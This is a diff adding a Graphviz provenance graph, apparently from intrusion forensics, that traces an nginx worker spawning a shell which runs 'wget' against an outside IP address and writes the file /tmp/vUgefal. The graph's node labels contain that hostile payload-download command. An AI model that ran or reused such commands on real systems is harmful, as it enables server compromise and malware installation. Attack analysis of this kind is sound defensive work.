@@ -1,0 +1,14 @@
+digraph aetia {
+  rankdir=TB;
+  node [shape=box];
+  n0 [label="NetworkEndpoint 81.49.200.166:80", peripheries=2, xlabel="root"];
+  n1 [label="Process 4721 nginx: worker process"];
+  n2 [label="Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal"];
+  n3 [label="Process 4991 wget http://81.49.200.166/vUgefal"];
+  n4 [label="File /tmp/vUgefal", style=filled, fillcolor=lightgrey, xlabel="target"];
+  n0 -> n1 [label="Recv"];
+  n1 -> n2 [label="Spawn"];
+  n2 -> n3 [label="Spawn"];
+  n3 -> n4 [label="Write"];
+}
+
